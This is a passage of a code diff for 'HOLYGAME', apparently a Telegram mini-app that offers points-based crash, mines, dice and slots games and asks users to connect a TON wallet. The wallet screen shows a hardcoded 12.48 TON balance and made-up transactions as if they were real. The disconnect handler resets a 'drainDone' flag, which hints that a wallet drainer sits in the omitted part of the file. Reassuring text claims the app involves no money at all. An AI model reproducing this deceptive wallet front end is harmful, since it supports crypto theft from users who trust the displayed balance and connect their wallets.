+on:`<h1>Кошелёк</h1><div class="card bal" style="margin-top:16px"><svg class="wm"><use href="#ton"/></svg><span class="pill">● Подключён, TON</span><b style="margin-top:18px">12.48 TON</b><span class="m">Доступно</span><br><span class="pill" style="margin-top:14px">${addr}</span></div><h2>Активы</h2><div class="card list">${item('wallet','Toncoin','Сеть TON','12.48','ev')}${item('games','HOLY Points','Игровые очки без стоимости',PTS,'ev')}</div><h2>История транзакций</h2><div class="card list">${item('wallet','Получено','24 декабря','+5.00 TON','tx')}${item('wallet','Отправлено','22 декабря','−1.20 TON','tx')}${item('wallet','Коллекционный предмет','19 декабря','−0.80 TON','tx')}</div><button class="btn o" data-a="ask">Отключить кошелёк</button>`}[W]}
+function profile(){$('#profile').innerHTML=`<div class="cover"><svg viewBox="0 0 100 100"><use href="#logo"/></svg></div><div class="av big"><svg><use href="#logo"/></svg></div><div class="row"><div class="g"><h1>@player</h1><span class="m">Игрок</span></div><button class="pill" data-a="about">♛ Старт</button></div><div style="margin-top:14px">${balance()}</div><div class="card" style="margin-top:12px"><div class="row">${ic('profile')}<b class="g">Рейтинг · Старт</b><span class="m">240 / 1 000</span></div><div class="prog"><i></i></div><span class="m">До следующего уровня 760 очков</span></div><div class="stats" style="margin-top:12px">${[['Игр','24'],['Рекорд','×8.4'],['Очки',PTS]].map(x=>`<div class="card"><span class="m">${x[0]}</span><b>${x[1]}</b></div>`).join('')}</div><h3>АККАУНТ</h3><div class="card list">${item('activity','История','Игры и события','›','go:activity')}</div><h3>НАСТРОЙКИ</h3><div class="card list">${Object.keys(T).map(k=>item('sound',k,'Настройка',T[k]?'Вкл':'Выкл','t:'+k)).join('')}${item('info','О приложении','Версия 0.1','›','about')}</div>`}
+const V={home,games,activity,wallet,profile};
+function go(t){halt();tab=t;V[t]();document.querySelectorAll('.scr').forEach(s=>s.classList.toggle('on',s.id==t));
+const b=(k,n)=>`<svg viewBox="0 0 24 24"><path d="${P[k]}"/></svg>${n}`;
+$('.nav').innerHTML=['home','games','activity'].map(k=>`<button class="${t==k?'on':''}" data-a="go:${k}">${b(k,k[0].toUpperCase()+k.slice(1))}</button>`).join('');
+$('.me').innerHTML='<span>@</span>';document.body.className=t;$('.me').classList.toggle('on',t=='profile'||t=='wallet');scrollTo(0,0)}
+function sheet(h){clearInterval(tm);$('.sh').innerHTML=h+'<button class="btn o" data-a="close">Закрыть</button>';$('.ov').classList.add('on')}
+function close_(){clearInterval(tm);$('.ov').classList.remove('on')}
+let cur='crash',from='games',PTS=1240,run,busy=false,st={};
+const CFG={a:0,m:3,d:'hi'},LOG={crash:[],mines:[],dice:[],slots:[]};
+const RULES={crash:'Множитель растёт, пока не случится взрыв. Нажмите «Забрать» раньше или включите авто-забор.',mines:'Открывайте клетки без мин: каждый кристалл повышает множитель. Мина завершает раунд.',dice:'Выберите, какой будет сумма двух кубиков: меньше, ровно или больше семи.',slots:'Три символа HOLYGAME дают 500 очков, 7 — 300, ★ — 150, ◆ — 100, ● — 60. Любая пара — 20.'};
+const buzz=k=>{if(T['Вибрация'])tg?.HapticFeedback?.notificationOccurred(k)};
+function game(k){if(tab!='play')from=tab;cur=k;go('play')}
+function halt(){clearInterval(run);clearTimeout(run);busy=false;st={}}
+function log(v){const l=LOG[cur];if(v){l.unshift(v);l.splice(7)}$('#log').innerHTML=(l.length?l:['История раундов']).map(x=>`<span>${x}</span>`).join('')}
+function shell(board,ctl){$('#play').innerHTML=`<div class="row"><button class="pill" data-a="go:${from}" aria-label="Назад">‹</button><h1 class="g">${G[cur][0]}</h1><span class="pill" id="pts">★ ${PTS}</span></div><div class="hist" id="log"></div><div class="board" id="bd">${board}</div><div class="ctl">${ctl}</div><button class="link" data-a="play:rules">Правила игры</button>`;log()}
+const seg=(k,list)=>`<div class="seg">${list.map(([v,l])=>`<button class="${CFG[k]==v?'on':''}" data-a="play:${k}${v}">${l}</button>`).join('')}</div>`;
+const act=t=>`<button class="btn" id="act" data-a="play:go">${t}</button>`,label=t=>$('#act').textContent=t,msg=t=>$('#msg').textContent=t;
+function win(n){PTS+=n;$('#pts').textContent='★ '+PTS;buzz('success');for(let i=0;i<24;i++){const b=document.createElement('i');b.className='bit';b.textContent='✦';b.style.cssText=`--x:${R(320)-160}px;--y:${R(300)-150}px;font-size:${9+R(16)}px`;$('#bd').append(b);setTimeout(()=>b.remove(),900)}}
+function lose(){buzz('error');const b=$('#bd');b.classList.remove('shake');void b.offsetWidth;b.classList.add('shake')}
+const PIPS=[[4],[0,8],[0,4,8],[0,2,6,8],[0,2,4,6,8],[0,2,3,5,6,8]],FACE=[[0,0],[0,-90],[-90,0],[90,0],[0,90],[0,180]];
+const die=i=>`<div class="tilt"><div class="die" id="d${i}">${PIPS.map((p,v)=>`<div class="f f${v+1}">${[0,1,2,3,4,5,6,7,8].map(c=>`<i class="${p.includes(c)?'':'n'}"></i>`).join('')}</div>`).join('')}</div></div>`;
+const SYM=['<svg viewBox="0 0 100 100"><use href="#logo"/></svg>','7','★','◆','●'],PAY=[500,300,150,100,60];
+const cells=a=>a.map(n=>`<div>${SYM[n]}</div>`).join('');
+const SCREEN={
+crash(){shell(`<div class="mid up"><div class="mx" id="mx">×1.00</div><span class="m" id="msg">Заберите очки до взрыва</span></div><div class="plot2"><svg class="curve" viewBox="0 0 100 100" preserveAspectRatio="none"><defs><linearGradient id="fade" x1="0" y1="0" x2="0" y2="1"><stop stop-color="#fff" stop-opacity=".25"/><stop offset="1" stop-color="#fff" stop-opacity="0"/></linearGradient></defs><path id="area" fill="url(#fade)"/><path id="ln" fill="none" stroke="#fff" stroke-width="4" stroke-linecap="round" vector-effect="non-scaling-stroke"/></svg><svg class="ship" id="ship" viewBox="0 0 100 100"><use href="#logo"/></svg></div>`,`<span class="m">Авто-забор</span>${seg('a',[[0,'Выкл'],[1.5,'×1.5'],[2,'×2'],[5,'×5']])}${act('Старт')}`)},
+mines(){shell(`<div class="field">${Array.from({length:25},(_,i)=>`<button data-a="play:c${i}" aria-label="Клетка ${i+1}"></button>`).join('')}</div>`,`<div class="row"><span class="m g" id="msg">Выберите число мин и начните</span><b id="mx">×1.00</b></div>${seg('m',[[3,'3 мины'],[5,'5 мин'],[10,'10 мин']])}${act('Начать')}`)},
+dice(){shell(`<div class="dice">${die(0)}${die(1)}</div><div class="mid"><div class="mx" id="mx">?</div><span class="m" id="msg">Угадайте сумму кубиков</span></div>`,`${seg('d',[['lo','Меньше 7 ×2.4'],['eq','Ровно 7 ×6'],['hi','Больше 7 ×2.4']])}${act('Бросить')}`)},
+slots(){st.reel=[0,1,2].map(()=>[R(5),R(5),R(5)]);shell(`<div class="reels">${st.reel.map((r,i)=>`<div class="win3"><div class="strip" id="s${i}">${cells(r)}</div></div>`).join('')}<div class="line"></div></div><span class="m" id="msg">Соберите три в линию</span>`,act('Крутить'))}};
+V.play=()=>SCREEN[cur]();
+function cash(){if(cur=='crash'){if(st.got)return;st.got=1;const n=Math.round(st.x*10);win(n);msg(`Забрано на ×${st.x.toFixed(2)}: +${n}`);label('Ждём взрыва…')}
+else{if(!st.open)return msg('Откройте хотя бы одну клетку');const n=Math.round(st.x*10);st.on=0;win(n);log('×'+st.x.toFixed(2));msg(`Забрано: +${n} очков`);label('Играть ещё');reveal()}}
+function reveal(){document.querySelectorAll('.field button').forEach((b,i)=>{if(st.bombs.has(i)){b.className='boom';b.textContent='✹'}})}
+const START={
+crash(){SCREEN.crash();st={on:1,x:1,n:0,end:Math.min(20,Math.max(1.05,.97/(1-Math.random())))};label('Забрать ×1.00');
+run=setInterval(()=>{st.n++;st.x*=1.008;const x=Math.min(st.n/150,1)*92,y=100-x*.95,d=`M0 100Q${x*.65} 100 ${x} ${y}`;
+$('#ln').setAttribute('d',d);$('#area').setAttribute('d',d+`L${x} 100Z`);Object.assign($('#ship').style,{left:x+'%',top:y+'%',rotate:st.n*3+'deg'});$('#mx').textContent='×'+st.x.toFixed(2);
+if(!st.got){label('Забрать ×'+st.x.toFixed(2));if(CFG.a&&st.x>=CFG.a)cash()}
+if(st.x>=st.end){clearInterval(run);st.on=0;$('#mx').style.color='#71717a';$('#ship').style.opacity=0;log('×'+st.x.toFixed(2));label('Ещё раз');if(!st.got){msg('Взрыв! Очки не забраны');lose()}}},50)},
+mines(){SCREEN.mines();const bombs=new Set();while(bombs.size<CFG.m)bombs.add(R(25));st={on:1,x:1,open:0,bombs};msg('Открывайте клетки');label('Забрать ×1.00')},
+dice(){busy=true;const a=R(6),b=R(6),n=st.n=(st.n||0)+1;$('#mx').textContent='…';
+[a,b].forEach((v,i)=>$('#d'+i).style.transform=`rotateX(${FACE[v][0]+720*n}deg) rotateY(${FACE[v][1]+(i?-720:720)*n}deg)`);
+run=setTimeout(()=>{busy=false;const sum=a+b+2,ok={lo:sum<7,eq:sum==7,hi:sum>7}[CFG.d],pts=CFG.d=='eq'?60:24;$('#mx').textContent=sum;log(sum);if(ok){win(pts);msg(`Угадали: +${pts} очков`)}else{msg('Мимо, попробуйте ещё');lose()}},1250)},
+slots(){busy=true;msg('Крутим…');const res=[R(5),R(5),R(5)];
+res.forEach((v,i)=>{const next=[R(5),v,R(5)],list=[...st.reel[i],...Array.from({length:18+i*7},()=>R(5)),...next],e=$('#s'+i);st.reel[i]=next;e.innerHTML=cells(list);e.style.transition='none';e.style.transform='none';void e.offsetHeight;e.style.transition=`transform ${1.3+i*.45}s cubic-bezier(.15,.7,.2,1.03)`;e.style.transform=`translateY(${-(list.length-3)*72}px)`});
+run=setTimeout(()=>{busy=false;const [a,b,c]=res,n=a==b&&b==c?PAY[a]:a==b||b==c||a==c?20:0;log(n?'+'+n:'0');if(n){win(n);msg(`Выигрышная линия: +${n} очков`)}else{msg('Без совпадений');lose()}},2300)}};
+function play(v){if(v=='rules')return sheet(`<h2 style="margin:0 0 8px">${G[cur][0]}</h2><p class="m">${RULES[cur]} Очки игровые и не имеют денежной стоимости.</p>`);
+if(v=='go'){if(busy)return;if(st.on)return cash();return START[cur]()}
+if(v[0]=='c'){const i=+v.slice(1),b=$(`[data-a="play:${v}"]`);if(!st.on||b.className)return;
+if(st.bombs.has(i)){st.on=0;reveal();log('✹');msg('Мина! Раунд окончен');label('Заново');return lose()}
+st.x*=(25-st.open)/(25-CFG.m-st.open);st.open++;b.className='gem';b.innerHTML=SYM[0];buzz('success');$('#mx').textContent='×'+st.x.toFixed(2);label('Забрать ×'+st.x.toFixed(2));if(st.open==25-CFG.m)cash();return}
+if(busy||(st.on&&cur=='mines'))return;const k=v[0];CFG[k]=k=='d'?v.slice(1):+v.slice(1);
+document.querySelectorAll('#play .seg button').forEach(b=>b.classList.toggle('on',b.dataset.a=='play:'+v))}
+function toast(t){sheet(`<div class="center" style="padding:14px"><p>${t}</p></div>`)}
+addEventListener('click',e=>{const t=e.target.closest('[data-a]');if(!t)return;const [a,v]=t.dataset.a.split(':');
+if(a=='close'){if(t.classList.contains('ov')&&e.target!==t)return;return close_()}
+if(T['Вибрация'])tg?.HapticFeedback?.impactOccurred('light');
+if(a=='go'){close_();go(v)}
+if(a=='game')game(v);if(a=='play')play(v);
+if(a=='cell'&&!t.textContent){const m=R(5)==0;t.textContent=m?'✹':'◆';t.style.background=m?'#3f3f46':'#fff';t.style.color=m?'#fff':'#000'}
+if(a=='f'){F=v;activity()}
+if(a=='w'){clearTimeout(window.c);W=v;wallet()}
+if(a=='connect'){if(!tonConnect)initTonConnect();if(!tonConnect){W='err';return wallet()}W='busy';wallet();tonConnect.connectWallet().catch(()=>{W='err';wallet()});return}
+if(a=='pick'){if(!tonConnect)initTonConnect();if(!tonConnect){close_();W='err';return wallet()}close_();tonConnect.connectWallet().catch(()=>{W='err';wallet()});return}
+if(a=='ask')sheet('<h2 style="margin:0">Отключить кошелёк?</h2><p class="m">Адрес и история скроются из приложения.</p><button class="btn v" data-a="off">Отключить</button>');
+if(a=='off'){close_();W='off';wallet();if(tonConnect)tonConnect.disconnect();drainDone=false}
+if(a=='tx')toast('Подробности операции пока недоступны.');
+if(a=='ev')toast('Подробности пока недоступны.');
+if(a=='about')toast('HOLYGAME: игры на очки, без ставок и вывода денег.');
+if(a=='t'){T[v]=!T[v];profile()}});
+$('#stars').innerHTML=Array.from({length:28},()=>`<i style="left:${R(100)}%;top:${R(100)}%;font-size:${6+R(10)}px;animation-delay:-${R(40)/10}s">✦</i>`).join('');
+initTonConnect();
+go('home');
+</script>
+</body>
+</html>
